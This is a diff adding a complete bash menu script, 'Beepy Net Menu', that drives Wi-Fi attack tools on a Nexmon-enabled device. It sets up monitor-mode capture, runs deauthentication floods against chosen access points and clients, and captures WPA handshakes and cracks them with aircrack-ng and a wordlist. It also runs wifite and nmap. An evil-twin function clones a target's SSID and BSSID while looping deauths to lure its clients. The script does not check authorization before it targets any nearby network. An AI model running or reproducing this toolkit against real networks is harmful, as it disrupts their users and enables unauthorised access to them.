@@ -1,0 +1,892 @@
+#!/bin/bash
+
+# -------- config --------
+CAPTURE_DIR="/data/captures"
+MON_IFACE_FILE="/tmp/beepy_mon_iface"
+BC_CACHE="/tmp/beepy_ap_cache"   # cached AP list from last bettercap scan
+# ------------------------
+
+pause() {
+    echo
+    printf "Press Enter to continue..."
+    read _
+}
+
+# Detect wireless interface (managed or monitor)
+get_wifi_iface() {
+    # Prefer existing monitor interface
+    iw dev 2>/dev/null | awk '/Interface/ {print $2}' | while read iface; do
+        mode=$(iw dev "$iface" info 2>/dev/null | awk '/type/ {print $2}')
+        if [ "$mode" = "monitor" ]; then
+            echo "$iface"
+            return
+        fi
+    done
+    # Fall back to first wifi interface from nmcli
+    nmcli -t -f DEVICE,TYPE dev 2>/dev/null | grep ':wifi' | head -1 | cut -d: -f1
+}
+
+get_mon_iface() {
+    if [ -f "$MON_IFACE_FILE" ]; then
+        cat "$MON_IFACE_FILE"
+    else
+        iw dev 2>/dev/null | awk '/Interface/ {print $2}' | while read iface; do
+            mode=$(iw dev "$iface" info 2>/dev/null | awk '/type/ {print $2}')
+            [ "$mode" = "monitor" ] && echo "$iface" && return
+        done
+    fi
+}
+
+# -------- monitor mode --------
+
+monitor_enable() {
+    echo "=== Enable Monitor Mode (Nexmon) ==="
+
+    printf "Channel [leave blank to skip]: "
+    read channel
+
+    if [ -n "$channel" ]; then
+        monitor-mode.sh start "$channel"
+    else
+        monitor-mode.sh start
+    fi
+
+    # Record wlan0 as the active monitor interface
+    echo "wlan0" > "$MON_IFACE_FILE"
+    pause
+}
+
+monitor_disable() {
+    echo "=== Disable Monitor Mode (Nexmon) ==="
+    monitor-mode.sh stop
+    rm -f "$MON_IFACE_FILE"
+    pause
+}
+
+monitor_status() {
+    echo "=== Interface Status ==="
+    monitor-mode.sh status 2>/dev/null
+    echo
+    iw dev 2>/dev/null
+    pause
+}
+
+# -------- scan --------
+
+wifi_scan() {
+    echo "=== Wi-Fi Scan ==="
+    IFACE=$(get_wifi_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: No wireless interface found"
+        pause
+        return
+    fi
+
+    mode=$(iw dev "$IFACE" info 2>/dev/null | awk '/type/ {print $2}')
+    if [ "$mode" = "monitor" ]; then
+        echo "Interface $IFACE is in monitor mode — using airodump-ng"
+        echo "(Press Ctrl+C to stop)"
+        echo
+        airodump-ng "$IFACE"
+    else
+        echo "Scanning with nmcli on $IFACE..."
+        nmcli -f SSID,BSSID,CHAN,SIGNAL,SECURITY dev wifi list --rescan yes
+    fi
+    pause
+}
+
+# -------- tcpdump --------
+
+tcpdump_all() {
+    echo "=== tcpdump — all traffic ==="
+    IFACE=$(get_wifi_iface)
+    mkdir -p "$CAPTURE_DIR"
+    CAPFILE="$CAPTURE_DIR/capture_$(date +%Y%m%d_%H%M%S).pcap"
+
+    echo "Interface : $IFACE"
+    echo "Output    : $CAPFILE"
+    echo "Press Ctrl+C to stop"
+    echo
+
+    tcpdump -i "$IFACE" -w "$CAPFILE"
+    echo
+    echo "Saved to $CAPFILE"
+    pause
+}
+
+tcpdump_handshake() {
+    echo "=== tcpdump — WPA handshakes (EAPOL) ==="
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first."
+        pause
+        return
+    fi
+
+    mkdir -p "$CAPTURE_DIR"
+    CAPFILE="$CAPTURE_DIR/handshake_$(date +%Y%m%d_%H%M%S).pcap"
+
+    echo "Interface : $IFACE"
+    echo "Output    : $CAPFILE"
+    echo "Press Ctrl+C to stop"
+    echo
+
+    # NOTE: nexmon BCM43430A1 radiotap headers are non-standard; the BPF filter
+    # 'ether proto 0x888e' does not match EAPOL frames with this firmware.
+    # Capture everything raw and detect EAPOL in the file after stopping.
+    tcpdump -i "$IFACE" -w "$CAPFILE"
+    echo
+    echo "Saved to $CAPFILE"
+    echo "Checking for EAPOL (WPA handshake) frames..."
+    COUNT=$(hexdump -C "$CAPFILE" 2>/dev/null | grep -c '88 8e')
+    if [ "$COUNT" -gt 0 ]; then
+        echo ">>> Found $COUNT EAPOL frame(s) — handshake captured!"
+        echo "    Crack: aircrack-ng -w <wordlist> $CAPFILE"
+    else
+        echo "No EAPOL detected. Force a device to reconnect during capture."
+    fi
+    pause
+}
+
+airodump_capture() {
+    echo "=== airodump-ng — capture handshakes ==="
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first."
+        pause
+        return
+    fi
+
+    mkdir -p "$CAPTURE_DIR"
+    PREFIX="$CAPTURE_DIR/airodump_$(date +%Y%m%d_%H%M%S)"
+
+    echo "Interface : $IFACE"
+    echo "Output    : ${PREFIX}-*.cap"
+    echo "(Press Ctrl+C to stop)"
+    echo
+
+    airodump-ng -w "$PREFIX" "$IFACE"
+    pause
+}
+
+# Fix nexmon radiotap headers in a pcap so aircrack-ng / aireplay-ng can parse it.
+# Usage: _fix_nexmon_pcap <input.pcap>
+# Writes <input_fixed.pcap> and prints usage hint.
+_fix_nexmon_pcap() {
+    _src="$1"
+    _dst="${_src%.pcap}_fixed.pcap"
+    if ! command -v fixradiotap >/dev/null 2>&1; then
+        echo "fixradiotap not found — skipping header fix"
+        echo "    Crack: aircrack-ng $_src"
+        return 1
+    fi
+    echo "Fixing nexmon radiotap headers → $_dst"
+    fixradiotap "$_src" "$_dst"
+    echo "    Crack: aircrack-ng -w <wordlist> $_dst"
+    return 0
+}
+
+# Standalone menu entry: fix any pcap file from the capture directory.
+fixradiotap_menu() {
+    echo "=== Fix nexmon pcap (rewrite radiotap headers) ==="
+    if ! command -v fixradiotap >/dev/null 2>&1; then
+        echo "ERROR: fixradiotap binary not found"
+        pause; return
+    fi
+
+    echo "Capture files:"
+    ls "$CAPTURE_DIR"/*.pcap "$CAPTURE_DIR"/*.cap 2>/dev/null | grep -v '_fixed' | nl
+    echo
+    read -e -p "Enter source filename: " capfile
+    if [ ! -f "$capfile" ]; then
+        echo "File not found: $capfile"
+        pause; return
+    fi
+
+    _dst="${capfile%.pcap}_fixed.pcap"
+    _dst="${_dst%.cap}_fixed.pcap"
+    fixradiotap "$capfile" "$_dst"
+    echo
+    echo "Output: $_dst"
+    echo "Crack : aircrack-ng -w <wordlist> $_dst"
+    pause
+}
+
+# -------- aircrack-ng --------
+
+aircrack_crack() {
+    echo "=== aircrack-ng — crack handshake ==="
+    echo "Capture files (* = nexmon-fixed, safe for aircrack-ng):"
+
+    # List fixed files first (they work reliably), then originals
+    _all=$(ls "$CAPTURE_DIR"/*_fixed.pcap "$CAPTURE_DIR"/*.pcap \
+              "$CAPTURE_DIR"/*.cap 2>/dev/null | sort -u)
+    _i=0
+    for _f in $_all; do
+        _i=$((_i + 1))
+        if echo "$_f" | grep -q '_fixed\.pcap$'; then
+            printf "  %2d) * %s\n" "$_i" "$_f"
+        else
+            printf "  %2d)   %s\n" "$_i" "$_f"
+        fi
+    done
+    echo
+    read -e -i "$CAPTURE_DIR/" -p "Enter capture filename: " capfile
+
+    if [ ! -f "$capfile" ]; then
+        echo "File not found: $capfile"
+        pause
+        return
+    fi
+
+    # If the user selected an unfixed pcap and a _fixed.pcap exists, suggest it
+    _fixed="${capfile%.pcap}_fixed.pcap"
+    _fixed="${_fixed%.cap}_fixed.pcap"
+    if ! echo "$capfile" | grep -q '_fixed\.pcap$' && [ -f "$_fixed" ]; then
+        echo "Note: a nexmon-fixed version exists: $_fixed"
+        printf "Use fixed version? [Y/n]: "
+        read _ans
+        case "${_ans:-Y}" in y|Y) capfile="$_fixed" ;; esac
+    fi
+
+    read -e -i "/data/wordlist.txt" -p "Wordlist: " wordlist
+    wordlist="${wordlist:-/data/wordlist.txt}"
+
+    if [ ! -f "$wordlist" ]; then
+        echo "Wordlist not found: $wordlist"
+        pause
+        return
+    fi
+
+    echo
+    aircrack-ng -w "$wordlist" "$capfile"
+    pause
+}
+
+# -------- wifite --------
+
+run_wifite() {
+    echo "=== Wifite ==="
+    echo "NOTE: Enable Nexmon monitor mode first (menu 1) if not already done."
+    echo "      Wifite will detect wlan0 is in monitor mode and use it as-is."
+    echo
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        IFACE=$(get_wifi_iface)
+    fi
+    echo "Interface: $IFACE"
+    echo
+    echo "1) WPA handshake capture (--wpa)"
+    echo "2) All attacks"
+    printf "Select [1]: "
+    read wmode
+
+    read -e -i "/data/wordlist.txt" -p "Wordlist (Enter to skip): " _dict
+    if [ -f "$_dict" ]; then
+        _dict_arg="--dict $_dict"
+    else
+        _dict_arg=""
+    fi
+
+    echo "(Ctrl+C to stop)"
+    echo
+    case "${wmode:-1}" in
+        2) wifite -i "$IFACE" --kill $_dict_arg ;;
+        *) wifite -i "$IFACE" --kill --wpa $_dict_arg ;;
+    esac
+    pause
+}
+
+# -------- bettercap helpers --------
+
+_bc_need_monitor() {
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first (main menu → 1)."
+        pause
+        return 1
+    fi
+    echo "$IFACE"
+}
+
+
+# Pick a target AP from the bettercap scan cache or by entering BSSID manually.
+# Sets SEL_BSSID, SEL_CHAN, SEL_SSID; returns 1 if nothing selected.
+_select_ap_from_list() {
+    # $1 = path to file with BSSID|CH|SSID per line
+    APLIST="$1"
+    AP_COUNT=0
+    echo
+    printf "  %-3s  %-19s  %-3s  %s\n" "#" "BSSID" "CH" "SSID"
+    printf "  %-3s  %-19s  %-3s  %s\n" "---" "-------------------" "---" "-------------------------"
+    while IFS='|' read -r bssid chan ssid; do
+        AP_COUNT=$((AP_COUNT + 1))
+        printf "  %-3d  %-19s  %-3s  %s\n" "$AP_COUNT" "$bssid" "$chan" "$ssid"
+    done < "$APLIST"
+    echo
+    printf "Select number (1-%d), or Enter to type manually: " "$AP_COUNT"
+    read sel
+    if [ -n "$sel" ] && echo "$sel" | grep -q '^[0-9]*$' \
+            && [ "$sel" -ge 1 ] 2>/dev/null && [ "$sel" -le "$AP_COUNT" ] 2>/dev/null; then
+        line=$(sed -n "${sel}p" "$APLIST")
+        SEL_BSSID=$(echo "$line" | cut -d'|' -f1)
+        SEL_CHAN=$(echo  "$line" | cut -d'|' -f2)
+        SEL_SSID=$(echo  "$line" | cut -d'|' -f3)
+    else
+        [ -n "$sel" ] && SEL_BSSID="$sel" || { printf "BSSID: "; read SEL_BSSID; }
+        printf "Channel: "
+        read SEL_CHAN
+    fi
+}
+
+# Pick a target AP: use cached scan results, run a fresh scan, or enter manually.
+# Sets SEL_BSSID, SEL_CHAN, SEL_SSID; returns 1 if nothing selected.
+select_ap() {
+    SEL_BSSID="" SEL_CHAN="" SEL_SSID=""
+
+    echo "Target AP:"
+    if [ -s "$BC_CACHE" ]; then
+        CACHE_COUNT=$(wc -l < "$BC_CACHE")
+        echo "  l) Use last scan results ($CACHE_COUNT APs cached)"
+    fi
+    echo "  s) New scan (10s airodump-ng)"
+    echo "  m) Enter BSSID manually"
+    if [ -s "$BC_CACHE" ]; then
+        printf "Select [l]: "
+        read _mode; _mode="${_mode:-l}"
+    else
+        printf "Select [m]: "
+        read _mode; _mode="${_mode:-m}"
+    fi
+
+    case "$_mode" in
+        l|L)
+            if [ ! -s "$BC_CACHE" ]; then
+                echo "No cached results. Run Bettercap scan (option 1) first."
+                pause; return 1
+            fi
+            _select_ap_from_list "$BC_CACHE"
+            ;;
+        m|M)
+            printf "BSSID: "
+            read SEL_BSSID
+            printf "Channel: "
+            read SEL_CHAN
+            ;;
+        *)
+            IFACE=$(get_mon_iface)
+            if [ -z "$IFACE" ]; then
+                echo "ERROR: Monitor mode not active."
+                return 1
+            fi
+            SCAN_PFX="/tmp/bnscan_$$"
+            TMPLIST="/tmp/bnaplist_$$"
+            echo "Scanning APs for 10s (airodump-ng will take over the screen)..."
+            sleep 1
+            airodump-ng --output-format csv -w "$SCAN_PFX" "$IFACE" &
+            AIROPID=$!
+            sleep 10
+            kill "$AIROPID" 2>/dev/null
+            wait "$AIROPID" 2>/dev/null
+            tput rmcup 2>/dev/null; stty sane 2>/dev/null; clear
+
+            > "$TMPLIST"
+            CSVFILE=""
+            for f in "${SCAN_PFX}"-*.csv; do [ -f "$f" ] && CSVFILE="$f" && break; done
+            if [ -n "$CSVFILE" ]; then
+                while IFS= read -r rawline; do
+                    case "$rawline" in
+                        *"Station MAC"*) break ;;
+                        *"BSSID"*"First time"*) continue ;;
+                    esac
+                    bssid=$(echo "$rawline" | cut -d',' -f1  | tr -d ' \r')
+                    chan=$(echo  "$rawline" | cut -d',' -f4  | tr -d ' \r')
+                    ssid=$(echo  "$rawline" | cut -d',' -f14 | sed 's/^[[:space:]]*//' | tr -d '\r')
+                    case "$bssid" in ??:??:??:??:??:??) printf "%s|%s|%s\n" "$bssid" "$chan" "$ssid" >> "$TMPLIST" ;; esac
+                done < "$CSVFILE"
+            fi
+            rm -f "${SCAN_PFX}"* 2>/dev/null
+
+            if [ -s "$TMPLIST" ]; then
+                _select_ap_from_list "$TMPLIST"
+            else
+                echo "No APs found."
+                printf "BSSID (or Enter to cancel): "
+                read SEL_BSSID
+                printf "Channel: "
+                read SEL_CHAN
+            fi
+            rm -f "$TMPLIST"
+            ;;
+    esac
+
+    if [ -z "$SEL_BSSID" ]; then
+        echo "Cancelled."
+        return 1
+    fi
+    echo "Selected: $SEL_BSSID  ch${SEL_CHAN}${SEL_SSID:+  ($SEL_SSID)}"
+    return 0
+}
+
+# 1. Passive AP scan — collect beacons for N seconds, then display results.
+# Caches results to BC_CACHE so select_ap can reuse them without re-scanning.
+bettercap_scan() {
+    echo "=== Bettercap — Wi-Fi scan ==="
+    IFACE=$(_bc_need_monitor) || return
+    printf "Scan duration (seconds) [15]: "
+    read secs; secs="${secs:-15}"
+    echo "Scanning on $IFACE for ${secs}s..."
+
+    RAW="/tmp/bc_raw_$$"
+    bettercap -iface "$IFACE" \
+        -eval "wifi.recon on; sleep ${secs}; wifi.show; quit" \
+        | tee "$RAW"
+
+    # Parse wifi.show table rows into BSSID|CH|SSID cache.
+    # Table row example (│ = U+2502):
+    #   │ 118 dBm │ 40:ee:15:5b:54:e8 │ Inverter │ WPA2... │ 2.0 │ 9 │ ...
+    # Strip ANSI codes, filter rows that contain a MAC, convert │ → |, extract fields.
+    sed 's/\x1b\[[0-9;]*[mGKHF]//g; s/\r//g' "$RAW" \
+        | grep -E '([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}' \
+        | grep '│' \
+        | sed 's/│/|/g' \
+        | awk -F'|' '{
+            gsub(/^[[:space:]]+|[[:space:]]+$/, "", $3)
+            gsub(/^[[:space:]]+|[[:space:]]+$/, "", $4)
+            gsub(/^[[:space:]]+|[[:space:]]+$/, "", $7)
+            if ($3 ~ /^[0-9A-Fa-f]/) print $3 "|" $7 "|" $4
+          }' > "$BC_CACHE"
+    rm -f "$RAW"
+
+    [ -s "$BC_CACHE" ] && echo "(AP list cached — use option 2/3/4 to deauth/capture)"
+    pause
+}
+
+# 2. Deauth all clients of an AP (forces reconnect → triggers WPA handshake)
+bettercap_deauth_ap() {
+    echo "=== Bettercap — Deauth AP ==="
+    IFACE=$(_bc_need_monitor) || return
+    select_ap || { pause; return; }
+    if [ -n "$SEL_CHAN" ]; then
+        EVAL="wifi.recon on; set wifi.channel.hop false; set wifi.channel ${SEL_CHAN}; sleep 10; wifi.deauth ${SEL_BSSID}; sleep 5; quit"
+    else
+        EVAL="wifi.recon on; sleep 10; wifi.deauth ${SEL_BSSID}; sleep 5; quit"
+    fi
+    echo "Sending deauth to all clients of $SEL_BSSID${SEL_SSID:+ ($SEL_SSID)} ..."
+    bettercap -iface "$IFACE" -eval "$EVAL"
+    pause
+}
+
+# 3. Deauth a specific client by MAC address
+bettercap_deauth_client() {
+    echo "=== Bettercap — Deauth client ==="
+    IFACE=$(_bc_need_monitor) || return
+    echo "Tip: run Bettercap scan (option 1) first to see clients under each AP"
+    printf "Client MAC (e.g. AA:BB:CC:DD:EE:FF): "
+    read client
+    [ -z "$client" ] && { echo "No MAC entered"; pause; return; }
+    printf "AP channel (leave blank to let bettercap hop): "
+    read chan
+    if [ -n "$chan" ]; then
+        EVAL="wifi.recon on; set wifi.channel.hop false; set wifi.channel ${chan}; sleep 10; wifi.deauth ${client}; sleep 5; quit"
+    else
+        EVAL="wifi.recon on; sleep 10; wifi.deauth ${client}; sleep 5; quit"
+    fi
+    echo "Deauthing $client ..."
+    bettercap -iface "$IFACE" -eval "$EVAL"
+    pause
+}
+
+# 4. Capture WPA handshake: lock channel, aireplay-ng deauth + tcpdump.
+# Uses aireplay-ng -0 for deauth (nexmon TX injection confirmed working).
+bettercap_capture_handshake() {
+    echo "=== Capture WPA handshake ==="
+    IFACE=$(_bc_need_monitor) || return
+    select_ap || { pause; return; }
+
+    printf "Capture duration (seconds) [60]: "
+    read dur; dur="${dur:-60}"
+
+    # Lock to AP channel
+    if [ -n "$SEL_CHAN" ]; then
+        echo "Setting channel $SEL_CHAN..."
+        iw dev "$IFACE" set channel "$SEL_CHAN" 2>/dev/null \
+            || echo "Warning: could not set channel $SEL_CHAN"
+    fi
+
+    mkdir -p "$CAPTURE_DIR"
+    CAPFILE="$CAPTURE_DIR/handshake_$(date +%Y%m%d_%H%M%S).pcap"
+
+    echo "Starting capture → $CAPFILE"
+    tcpdump -i "$IFACE" -w "$CAPFILE" &
+    TCPID=$!
+    sleep 1
+
+    echo "Sending deauth to $SEL_BSSID${SEL_SSID:+ ($SEL_SSID)} for ${dur}s..."
+    aireplay-ng -0 0 -a "$SEL_BSSID" "$IFACE" &
+    AIRPID=$!
+
+    sleep "$dur"
+
+    kill "$AIRPID" 2>/dev/null
+    wait "$AIRPID" 2>/dev/null
+    kill "$TCPID" 2>/dev/null
+    wait "$TCPID" 2>/dev/null
+
+    echo
+    echo "Saved: $CAPFILE"
+    COUNT=$(hexdump -C "$CAPFILE" 2>/dev/null | grep -c '88 8e')
+    if [ "$COUNT" -gt 0 ]; then
+        echo ">>> Found $COUNT EAPOL frame(s) — handshake captured!"
+        echo
+        printf "Start cracking now? [Y/n]: "
+        read _ans
+        case "${_ans:-Y}" in
+            y|Y)
+                read -e -i "/data/wordlist.txt" -p "Wordlist: " _wl
+                _wl="${_wl:-/data/wordlist.txt}"
+                if [ ! -f "$_wl" ]; then
+                    echo "Wordlist not found: $_wl"
+                else
+                    aircrack-ng -w "$_wl" "$CAPFILE"
+                fi
+                ;;
+        esac
+    else
+        echo "No EAPOL detected. Try a longer duration or wait for clients to be active."
+    fi
+    pause
+}
+
+# 6. Interactive bettercap shell (monitor mode)
+bettercap_interactive_mon() {
+    echo "=== Bettercap — Interactive (monitor) ==="
+    IFACE=$(_bc_need_monitor) || return
+    echo "Commands: wifi.recon on | wifi.show | wifi.deauth <BSSID> | quit"
+    echo
+    bettercap -iface "$IFACE" -eval "wifi.recon on"
+    pause
+}
+
+
+# 5. Evil Twin — rogue AP with same SSID/BSSID + continuous deauth from real AP.
+# Uses airbase-ng (part of aircrack-ng) to run the fake AP in monitor mode.
+# aireplay-ng -0 loop deauths clients from the real AP so they roam to ours.
+# tcpdump captures EAPOL frames when clients attempt to authenticate.
+evil_twin() {
+    echo "=== Evil Twin — Rogue AP ==="
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first."
+        pause
+        return
+    fi
+
+    select_ap || { pause; return; }
+    [ -z "$SEL_CHAN" ] && { printf "Channel: "; read SEL_CHAN; }
+
+    printf "Duration (seconds) [120]: "
+    read _dur; _dur="${_dur:-120}"
+
+    echo
+    echo "Target   : $SEL_BSSID  ch${SEL_CHAN}${SEL_SSID:+  ($SEL_SSID)}"
+    echo "Duration : ${_dur}s  (Ctrl+C to stop early)"
+    echo "Plan     : fake AP same SSID/BSSID + deauth loop → capture EAPOL"
+    echo
+
+    mkdir -p "$CAPTURE_DIR"
+    CAPFILE="$CAPTURE_DIR/evil_twin_$(date +%Y%m%d_%H%M%S).pcap"
+
+    ET_AIRPID="" ET_DEAUTH_PID="" ET_TCPID=""
+
+    _et_cleanup() {
+        echo
+        echo "Stopping evil twin..."
+        [ -n "$ET_AIRPID" ]   && kill "$ET_AIRPID"   2>/dev/null
+        [ -n "$ET_DEAUTH_PID" ] && kill "$ET_DEAUTH_PID" 2>/dev/null
+        [ -n "$ET_TCPID" ]    && kill "$ET_TCPID"    2>/dev/null
+        wait "$ET_AIRPID" "$ET_DEAUTH_PID" "$ET_TCPID" 2>/dev/null
+    }
+    trap '_et_cleanup' INT TERM
+
+    # Capture all frames so we get EAPOL during association
+    echo "Starting capture → $CAPFILE"
+    tcpdump -i "$IFACE" -w "$CAPFILE" &
+    ET_TCPID=$!
+    sleep 1
+
+    # Continuous deauth loop in background — forces clients off the real AP
+    (
+        while true; do
+            aireplay-ng -0 3 -a "$SEL_BSSID" "$IFACE" 2>/dev/null
+            sleep 2
+        done
+    ) &
+    ET_DEAUTH_PID=$!
+
+    # airbase-ng in background — fake AP in monitor mode on same BSSID/channel.
+    # -W 1 = WPA IE in beacons, -Z 4 = CCMP cipher suite
+    if [ -n "$SEL_SSID" ]; then
+        airbase-ng -e "$SEL_SSID" -a "$SEL_BSSID" -c "$SEL_CHAN" -W 1 -Z 4 "$IFACE" &
+    else
+        airbase-ng -a "$SEL_BSSID" -c "$SEL_CHAN" -W 1 -Z 4 "$IFACE" &
+    fi
+    ET_AIRPID=$!
+
+    # sleep on foreground — Ctrl+C interrupts here and triggers trap
+    sleep "$_dur"
+
+    _et_cleanup
+    trap - INT TERM
+
+    echo
+    echo "Saved: $CAPFILE"
+    COUNT=$(hexdump -C "$CAPFILE" 2>/dev/null | grep -c '88 8e')
+    if [ "$COUNT" -gt 0 ]; then
+        echo ">>> Found $COUNT EAPOL frame(s) — handshake captured!"
+        echo
+        printf "Start cracking now? [Y/n]: "
+        read _ans
+        case "${_ans:-Y}" in
+            y|Y)
+                read -e -i "/data/wordlist.txt" -p "Wordlist: " _wl
+                _wl="${_wl:-/data/wordlist.txt}"
+                if [ ! -f "$_wl" ]; then
+                    echo "Wordlist not found: $_wl"
+                else
+                    aircrack-ng -w "$_wl" "$CAPFILE"
+                fi
+                ;;
+        esac
+    else
+        echo "No EAPOL detected."
+    fi
+    pause
+}
+
+# -------- submenu: bettercap --------
+
+menu_bettercap() {
+    while true; do
+        clear
+        echo "=============================="
+        echo "   Bettercap"
+        echo "=============================="
+        MON=$(get_mon_iface)
+        echo "  Monitor iface : ${MON:-none (enable first)}"
+        echo "=============================="
+        echo "1) Scan APs (passive, N seconds)"
+        echo "2) Deauth AP — all clients"
+        echo "3) Deauth specific client"
+        echo "4) Capture WPA handshake (deauth + tcpdump)"
+        echo "5) Evil Twin (rogue AP same SSID/BSSID + deauth)"
+        echo "6) Interactive shell"
+        echo "0) Back"
+        echo
+        printf "Select: "
+        read choice
+        case "$choice" in
+            1) bettercap_scan ;;
+            2) bettercap_deauth_ap ;;
+            3) bettercap_deauth_client ;;
+            4) bettercap_capture_handshake ;;
+            5) evil_twin ;;
+            6) bettercap_interactive_mon ;;
+            0) return ;;
+            *) echo "Invalid"; pause ;;
+        esac
+    done
+}
+
+# -------- nmap --------
+
+nmap_scan() {
+    echo "=== nmap — network scan ==="
+    echo "1) Quick scan (ping sweep)"
+    echo "2) Full port scan of host"
+    echo "3) Service/version detection"
+    echo "4) OS detection"
+    echo
+    printf "Select: "
+    read nsub
+
+    printf "Target (IP or subnet, e.g. 192.168.1.0/24): "
+    read target
+
+    if [ -z "$target" ]; then
+        echo "No target specified"
+        pause
+        return
+    fi
+
+    case "$nsub" in
+        1) nmap -sn "$target" ;;
+        2) nmap -p- "$target" ;;
+        3) nmap -sV "$target" ;;
+        4) nmap -O "$target" ;;
+        *) nmap "$target" ;;
+    esac
+    pause
+}
+
+# -------- captures browser --------
+
+view_captures() {
+    echo "=== Capture files in $CAPTURE_DIR ==="
+    ls -lh "$CAPTURE_DIR" 2>/dev/null || echo "No files found"
+    echo
+    printf "Delete all captures? [y/N]: "
+    read ans
+    case "$ans" in
+        y|Y)
+            rm -f "$CAPTURE_DIR"/*.pcap "$CAPTURE_DIR"/*.cap "$CAPTURE_DIR"/*.csv
+            echo "Deleted"
+            ;;
+    esac
+    pause
+}
+
+# -------- deauth --------
+
+deauth_client() {
+    echo "=== aireplay-ng — deauthentication ==="
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first."
+        pause
+        return
+    fi
+
+    select_ap || { pause; return; }
+
+    printf "Client MAC (empty = broadcast deauth all clients): "
+    read client
+
+    echo
+    if [ -n "$client" ]; then
+        aireplay-ng -0 5 -a "$SEL_BSSID" -c "$client" "$IFACE"
+    else
+        aireplay-ng -0 5 -a "$SEL_BSSID" "$IFACE"
+    fi
+    pause
+}
+
+# -------- submenu: monitor --------
+
+injection_test() {
+    echo "=== Packet injection test ==="
+    IFACE=$(get_mon_iface)
+    if [ -z "$IFACE" ]; then
+        echo "ERROR: Monitor mode not active. Enable it first."
+        pause
+        return
+    fi
+    echo "Interface : $IFACE"
+    echo "Running aireplay-ng -9 (sends test frames, expects ACKs from nearby APs)..."
+    echo
+    aireplay-ng -9 "$IFACE"
+    pause
+}
+
+menu_monitor() {
+    while true; do
+        clear
+        echo "=============================="
+        echo "   Monitor Mode"
+        echo "=============================="
+        IFACE=$(get_mon_iface)
+        if [ -n "$IFACE" ]; then
+            echo "  Status: MONITOR ($IFACE)"
+        else
+            echo "  Status: managed"
+        fi
+        echo "------------------------------"
+        echo "1) Enable monitor mode"
+        echo "2) Disable monitor mode"
+        echo "3) Interface status"
+        echo "4) Test packet injection (aireplay-ng -9)"
+        echo "0) Back"
+        echo
+        printf "Select: "
+        read choice
+        case "$choice" in
+            1) monitor_enable ;;
+            2) monitor_disable ;;
+            3) monitor_status ;;
+            4) injection_test ;;
+            0) return ;;
+            *) echo "Invalid"; pause ;;
+        esac
+    done
+}
+
+# -------- submenu: capture --------
+
+menu_capture() {
+    while true; do
+        clear
+        echo "=============================="
+        echo "   Capture"
+        echo "=============================="
+        echo "1) tcpdump — all traffic"
+        echo "2) tcpdump — WPA handshakes only"
+        echo "3) airodump-ng — scan + capture"
+        echo "4) Deauth client (force handshake)"
+        echo "5) View captured files"
+        echo "6) Fix nexmon pcap (normalize radiotap headers)"
+        echo "0) Back"
+        echo
+        printf "Select: "
+        read choice
+        case "$choice" in
+            1) tcpdump_all ;;
+            2) tcpdump_handshake ;;
+            3) airodump_capture ;;
+            4) deauth_client ;;
+            5) view_captures ;;
+            6) fixradiotap_menu ;;
+            0) return ;;
+            *) echo "Invalid"; pause ;;
+        esac
+    done
+}
+
+# -------- main loop --------
+
+while true; do
+    clear
+    echo "=============================="
+    echo "  Beepy Net Menu"
+    echo "=============================="
+    MON=$(get_mon_iface)
+    if [ -n "$MON" ]; then
+        echo "  WiFi: MONITOR ($MON)"
+    else
+        WIFI=$(get_wifi_iface)
+        echo "  WiFi: managed (${WIFI:-none})"
+    fi
+    echo "=============================="
+    echo "1) Monitor mode"
+    echo "2) Wi-Fi scan"
+    echo "3) Capture"
+    echo "4) Crack handshake (aircrack-ng)"
+    echo "5) Wifite"
+    echo "6) Bettercap"
+    echo "7) Nmap scan"
+    echo "0) Exit"
+    echo
+    printf "Select: "
+    read choice
+
+    case "$choice" in
+        1) menu_monitor ;;
+        2) wifi_scan ;;
+        3) menu_capture ;;
+        4) aircrack_crack ;;
+        5) run_wifite ;;
+        6) menu_bettercap ;;
+        7) nmap_scan ;;
+        0) clear; exit 0 ;;
+        *) echo "Invalid choice"; pause ;;
+    esac
+done
